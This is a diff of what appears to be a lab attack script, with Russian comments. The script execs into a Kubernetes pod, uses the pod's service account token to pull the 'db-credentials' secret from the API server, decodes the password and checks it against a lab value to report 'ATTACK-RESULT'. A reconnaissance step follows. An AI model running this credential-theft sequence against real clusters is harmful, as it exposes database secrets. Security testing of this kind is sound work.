@@ -17,7 +17,8 @@ kubectl -n $NS exec $POD -- sh -c "
   echo '--- расшифровка password:'
   curl -sk -m10 -H \"Authorization: Bearer \$TOKEN\" \
     https://\$KUBERNETES_SERVICE_HOST/api/v1/namespaces/$NS/secrets/db-credentials \
-  | grep '\"password\"' | cut -d'\"' -f4 | base64 -d; echo
+  | grep '\"password\"' | cut -d'\"' -f4 | base64 -d > /tmp/pw.txt; cat /tmp/pw.txt; echo
+  if [ \"\$(cat /tmp/pw.txt)\" = 'Sup3rS3cret-lab-only' ]; then echo 'ATTACK-RESULT: success'; else echo 'ATTACK-RESULT: failed'; fi
 "
 
 echo "== 3. Разведка: что ещё можно (чтение подов, а kube-system запрещено)"
